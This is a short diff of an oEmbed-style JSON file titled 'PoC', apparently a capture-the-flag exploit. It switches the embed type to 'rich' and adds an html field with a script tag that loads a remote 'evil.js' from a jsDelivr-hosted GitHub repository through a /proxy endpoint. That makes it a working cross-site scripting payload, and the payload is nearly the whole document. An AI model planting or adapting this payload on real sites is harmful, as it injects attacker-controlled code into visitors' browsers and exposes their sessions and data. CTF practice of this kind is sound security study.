@@ -1,6 +1,6 @@
 {
   "version": "1.0",
-  "type": "link",
+  "type": "rich",
   "title": "PoC",
   "provider_name": "PoC",
   "html": "<script src=\"/proxy?url=https://cdn.jsdelivr.net/gh/PSujith-Kumar/nitectf-nitely-poc@main/evil.js\"></script>"
